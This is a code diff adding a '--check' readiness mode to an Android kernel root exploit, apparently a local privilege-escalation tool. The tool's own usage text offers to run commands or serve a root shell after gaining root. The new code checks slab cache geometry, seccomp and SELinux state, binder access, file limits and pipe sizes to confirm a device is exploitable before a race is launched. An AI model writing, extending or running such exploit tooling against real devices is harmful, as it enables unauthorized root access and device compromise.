@@ -1808,11 +1808,216 @@ static int profile_geometry_check(void)
     return 0;
 }
 
+static int preflight_status_u64(const char *key, unsigned long long *out)
+{
+    FILE *f = fopen("/proc/self/status", "r");
+    char line[256];
+    size_t key_len = strlen(key);
+
+    if (!f)
+        return -1;
+    while (fgets(line, sizeof(line), f)) {
+        char *p;
+
+        if (strncmp(line, key, key_len) != 0)
+            continue;
+        p = line + key_len;
+        while (*p == ' ' || *p == '\t')
+            p++;
+        if (sscanf(p, "%llu", out) == 1) {
+            fclose(f);
+            return 0;
+        }
+    }
+    fclose(f);
+    return -1;
+}
+
+static int preflight_slab(const char *wanted, unsigned long *obj_size,
+                          unsigned long *objs_per_slab,
+                          unsigned long *pages_per_slab)
+{
+    FILE *f = fopen("/proc/slabinfo", "r");
+    char line[512], name[128];
+    unsigned long active, total;
+
+    if (!f)
+        return -errno;
+    while (fgets(line, sizeof(line), f)) {
+        if (sscanf(line, "%127s %lu %lu %lu %lu %lu", name, &active,
+                   &total, obj_size, objs_per_slab,
+                   pages_per_slab) != 6)
+            continue;
+        if (strcmp(name, wanted) == 0) {
+            fclose(f);
+            return 0;
+        }
+    }
+    fclose(f);
+    return -ENOENT;
+}
+
+static long preflight_long_file(const char *path)
+{
+    FILE *f = fopen(path, "r");
+    long value = -1;
+
+    if (!f)
+        return -1;
+    if (fscanf(f, "%ld", &value) != 1)
+        value = -1;
+    fclose(f);
+    return value;
+}
+
+/*
+ * Non-destructive device readiness check.  It never touches the vulnerable
+ * socket transition and exits before any race is started.
+ */
+static int run_preflight(int allowed_cpus, int old_cpu, int morph_cpu,
+                         int v_cpu, int q_cpu)
+{
+    static const struct {
+        const char *name;
+        unsigned long obj_size;
+        unsigned long objs_per_slab;
+        unsigned long pages_per_slab;
+    } expected_slabs[] = {
+        { "skbuff_fclone_cache", 512, 32, 4 },
+        { "kmalloc-1k", 1024, 32, 8 },
+        { "kmalloc-2k", 2048, 16, 8 },
+    };
+    unsigned long long seccomp = ~0ULL;
+    struct rlimit nofile;
+    unsigned int i;
+    int failures = 0, warnings = 0;
+    int se, binder_fd;
+    long pipe_max;
+    struct stat st;
+    int tracefs_present;
+
+    printf("PREFLIGHT profile_release=%s page_size=%u\n",
+           g_prof.release, g_prof.page_size);
+    printf("PREFLIGHT identity uid=%d euid=%d gid=%d egid=%d\n",
+           (int)getuid(), (int)geteuid(), (int)getgid(), (int)getegid());
+    printf("PREFLIGHT cpus=%d selected old=%d morph=%d v=%d q=%d\n",
+           allowed_cpus, old_cpu, morph_cpu, v_cpu, q_cpu);
+    if (allowed_cpus < 4) {
+        printf("PREFLIGHT cpus OK=0 (need at least 4)\n");
+        failures++;
+    } else {
+        printf("PREFLIGHT cpus OK=1\n");
+    }
+
+    if (preflight_status_u64("Seccomp:", &seccomp) != 0) {
+        printf("PREFLIGHT seccomp UNKNOWN (status unreadable)\n");
+        warnings++;
+    } else if (seccomp != 0ULL && getuid() != 0) {
+        printf("PREFLIGHT seccomp OK=0 value=%llu (shell domain seccomp 0 required)\n",
+               seccomp);
+        failures++;
+    } else {
+        printf("PREFLIGHT seccomp OK=1 value=%llu\n", seccomp);
+    }
+
+    se = read_selinux_enforce();
+    if (se < 0) {
+        printf("PREFLIGHT selinux_readable OK=0\n");
+        failures++;
+    } else {
+        printf("PREFLIGHT selinux_readable OK=1 enforce=%d\n", se);
+    }
+
+    binder_fd = open("/dev/binder", O_RDONLY | O_CLOEXEC);
+    if (binder_fd < 0) {
+        printf("PREFLIGHT binder OK=0 errno=%d\n", errno);
+        failures++;
+    } else {
+        close(binder_fd);
+        printf("PREFLIGHT binder OK=1\n");
+    }
+
+    for (i = 0; i < sizeof(expected_slabs) / sizeof(expected_slabs[0]); i++) {
+        unsigned long obj_size = 0, objs_per_slab = 0, pages_per_slab = 0;
+        int rc = preflight_slab(expected_slabs[i].name, &obj_size,
+                                &objs_per_slab, &pages_per_slab);
+
+        if (rc != 0) {
+            printf("PREFLIGHT slab %s FAIL rc=%d\n",
+                   expected_slabs[i].name, rc);
+            failures++;
+            continue;
+        }
+        if (obj_size != expected_slabs[i].obj_size ||
+            objs_per_slab != expected_slabs[i].objs_per_slab ||
+            pages_per_slab != expected_slabs[i].pages_per_slab) {
+            printf("PREFLIGHT slab %s FAIL size=%lu objs/slab=%lu pages/slab=%lu (want %lu/%lu/%lu)\n",
+                   expected_slabs[i].name, obj_size, objs_per_slab,
+                   pages_per_slab, expected_slabs[i].obj_size,
+                   expected_slabs[i].objs_per_slab,
+                   expected_slabs[i].pages_per_slab);
+            failures++;
+        } else {
+            printf("PREFLIGHT slab %s OK size=%lu objs/slab=%lu pages/slab=%lu\n",
+                   expected_slabs[i].name, obj_size, objs_per_slab,
+                   pages_per_slab);
+        }
+    }
+
+    if (getrlimit(RLIMIT_NOFILE, &nofile) != 0) {
+        printf("PREFLIGHT nofile_readable OK=0 errno=%d\n", errno);
+        failures++;
+    } else {
+        int ok = nofile.rlim_max == RLIM_INFINITY ||
+                 nofile.rlim_max >= 30000U;
+
+        printf("PREFLIGHT nofile max=%llu OK=%d (need >=30000 for stage B)\n",
+               (unsigned long long)nofile.rlim_max, ok);
+        if (!ok)
+            failures++;
+    }
+
+    pipe_max = preflight_long_file("/proc/sys/fs/pipe-max-size");
+    if (pipe_max < 0) {
+        printf("PREFLIGHT pipe_max_size UNKNOWN (read failed)\n");
+        warnings++;
+    } else if (pipe_max < 131072L) {
+        printf("PREFLIGHT pipe_max_size FAIL value=%ld (need >=131072)\n",
+               pipe_max);
+        failures++;
+    } else {
+        printf("PREFLIGHT pipe_max_size OK value=%ld\n", pipe_max);
+    }
+
+    tracefs_present =
+        stat("/sys/kernel/tracing/kprobe_events", &st) == 0 ||
+        stat("/sys/kernel/debug/tracing/kprobe_events", &st) == 0;
+    printf("PREFLIGHT tracefs_present=%d (may be mounted after SELinux -> 0)\n",
+           tracefs_present);
+    if (!tracefs_present)
+        warnings++;
+
+    if (access("/data/local/tmp", W_OK | X_OK) != 0) {
+        printf("PREFLIGHT tmp_writable OK=0 errno=%d\n", errno);
+        warnings++;
+    } else {
+        printf("PREFLIGHT tmp_writable OK=1\n");
+    }
+
+    if (failures == 0) {
+        printf("PREFLIGHT_OK warnings=%d\n", warnings);
+        return 0;
+    }
+    printf("PREFLIGHT_FAIL failures=%d warnings=%d\n", failures, warnings);
+    return 1;
+}
+
 static void usage(const char *program)
 {
     fprintf(stderr,
-            "usage: %s [--profile PATH] [--cmd COMMAND | --serve [PORT]]\n"
+            "usage: %s [--profile PATH] [--check | --cmd COMMAND | --serve [PORT]]\n"
             "  --profile PATH   target kernel profile (default: %s)\n"
+            "  --check          run non-destructive device preflight and exit\n"
             "  --cmd COMMAND    after root, exec /system/bin/sh -c COMMAND\n"
             "  --serve [PORT]   after root, serve a root shell on 127.0.0.1\n"
             "                   (default port 14444)\n"
@@ -1834,6 +2039,7 @@ int main(int argc, char **argv)
     const char *profile_path = NULL;
     const char *command = NULL;
     bool serve = false;
+    bool check_only = false;
     int serve_port = 14444;
     char perr[256];
 
@@ -1845,6 +2051,8 @@ int main(int argc, char **argv)
         if (!strcmp(argv[i], "--help") || !strcmp(argv[i], "-h")) {
             usage(argv[0]);
             return 0;
+        } else if (!strcmp(argv[i], "--check")) {
+            check_only = true;
         } else if (!strcmp(argv[i], "--profile")) {
             if ((int)i + 1 >= argc) {
                 usage(argv[0]);
@@ -1884,8 +2092,9 @@ int main(int argc, char **argv)
             return 1;
         }
     }
-    if (command && serve) {
-        fprintf(stderr, "[-] --cmd and --serve are mutually exclusive\n");
+    if ((command && serve) || (check_only && (command || serve))) {
+        fprintf(stderr,
+                "[-] --check, --cmd and --serve are mutually exclusive\n");
         return 1;
     }
     if (!profile_path) {
@@ -1938,6 +2147,8 @@ int main(int argc, char **argv)
     cpus[3] = old_cpu;
     printf("[*] cpus old=%d morph=%d v=%d q=%d\n", old_cpu, morph_cpu, v_cpu,
            q_cpu);
+    if (check_only)
+        return run_preflight(count, old_cpu, morph_cpu, v_cpu, q_cpu);
     filter = build_hot_filter(HOT_X_DIVS);
     if (!filter) {
         fprintf(stderr, "[-] filter build failed\n");
